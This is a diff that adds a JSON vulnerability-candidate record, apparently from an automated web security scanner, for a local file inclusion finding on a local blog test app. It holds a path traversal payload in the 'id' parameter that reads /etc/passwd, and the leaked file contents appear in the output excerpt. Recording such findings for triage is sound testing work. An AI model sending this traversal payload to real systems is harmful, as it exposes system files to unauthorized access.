@@ -1,0 +1,117 @@
+{
+  "candidate_id": "cand-0026-http-127-0-0-1-63844-post-php-id-introduction-to",
+  "vuln_class": "LFI",
+  "target": "http://127.0.0.1:63844",
+  "surface": "http://127.0.0.1:63844/post.php?id=Introduction-to-Machine-Learning.php",
+  "parameter": "id",
+  "summary": "LFI candidate from http_request: file_read_output",
+  "score": 1.0,
+  "evidence_ids": [
+    "evi-20261018071616-4640d6"
+  ],
+  "missing": [],
+  "state": "discovered",
+  "source": "evidence",
+  "support_count": 1,
+  "source_tools": [
+    "http_request"
+  ],
+  "signal_types": [
+    "vuln"
+  ],
+  "deterministic_evidence_score": 1.0,
+  "evidence_slices": [
+    {
+      "evidence_id": "evi-20261018071616-4640d6",
+      "tool": "http_request",
+      "target": "http://127.0.0.1:63844/post.php?id=Introduction-to-Machine-Learning.php",
+      "request": {
+        "method": "GET",
+        "url": "http://127.0.0.1:63844/post.php?id=Introduction-to-Machine-Learning.php",
+        "path": null,
+        "params": {
+          "id": "../../../../etc/passwd"
+        },
+        "parameter": null,
+        "location": null,
+        "baseline_value": null,
+        "template_id": null,
+        "data_keys": [],
+        "json_keys": []
+      },
+      "exit_code": 0,
+      "observations": [
+        {
+          "type": "endpoint",
+          "value": "http://127.0.0.1:63844/post.php?id=Introduction-to-Machine-Learning.php&id=..%2F..%2F..%2F..%2Fetc%2Fpasswd",
+          "confidence": 0.95
+        },
+        {
+          "type": "http_status",
+          "value": "200",
+          "confidence": 0.95
+        },
+        {
+          "type": "service",
+          "value": "text/html; charset=UTF-8",
+          "confidence": 0.7
+        },
+        {
+          "type": "service",
+          "value": "server:BaseHTTP/0.6 Python/3.11.15, Apache/2.4.54 (Debian)",
+          "confidence": 0.72
+        },
+        {
+          "type": "service",
+          "value": "x-powered-by:PHP/7.4.33",
+          "confidence": 0.72
+        },
+        {
+          "type": "parameter",
+          "value": "id",
+          "confidence": 0.8
+        },
+        {
+          "type": "service",
+          "value": "title:Encoder64 Blog | Post not found",
+          "confidence": 0.7
+        },
+        {
+          "type": "endpoint",
+          "value": "http://127.0.0.1:63844/index.php",
+          "confidence": 0.75
+        },
+        {
+          "type": "endpoint",
+          "value": "http://127.0.0.1:63844/about.php",
+          "confidence": 0.75
+        },
+        {
+          "type": "endpoint",
+          "value": "http://127.0.0.1:63844/contact.php",
+          "confidence": 0.75
+        },
+        {
+          "type": "endpoint",
+          "value": "https://cdn.jsdelivr.net/npm/bootstrap@5.3.0/dist/js/bootstrap.bundle.min.js",
+          "confidence": 0.65
+        },
+        {
+          "type": "endpoint",
+          "value": "https://cdn.jsdelivr.net/npm/bootstrap@5.3.0/dist/css/bootstrap.min.css",
+          "confidence": 0.74
+        }
+      ],
+      "stdout_excerpt": "URL: http://127.0.0.1:63844/post.php?id=Introduction-to-Machine-Learning.php&id=..%2F..%2F..%2F..%2Fetc%2Fpasswd Status: 200 Title: Encoder64 Blog | Post not found Body: root:x:0:0:root:/root:/bin/bash daemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin bin:x:2:2:bin:/bin:/usr/sbin/nologin sys:x:3:3:sys:/dev:/usr/sbin/nologin sync:x:4:65534:sync:/bin:/bin/sync games:x:5:60:games:/usr/games:/usr/sbin/nologin man:x:6:12:man:/var/cache/man:/usr/sbin/nologin lp:x:7:7:lp:/var/spool/lpd:/usr/sbin/nologin mail:x:8:8:mail:/var/mail:/usr/sbin/nologin news:x:9:9:news:/var/spool/news:/usr/sbin/nologin uucp:x:10:10:uucp:/var/spool/uucp:/usr/sbin/nologin proxy:x:13:13:proxy:/bin:/usr/sbin/nologin www-data...",
+      "stderr_excerpt": "",
+      "deterministic_score": 1.0,
+      "score_reasons": [
+        "step succeeded",
+        "vulnerability observation",
+        "proof-like response marker",
+        "high-impact deterministic marker"
+      ]
+    }
+  ],
+  "baron_task": "Judge whether this candidate is a real issue, a false positive, or needs a specific next probe."
+}
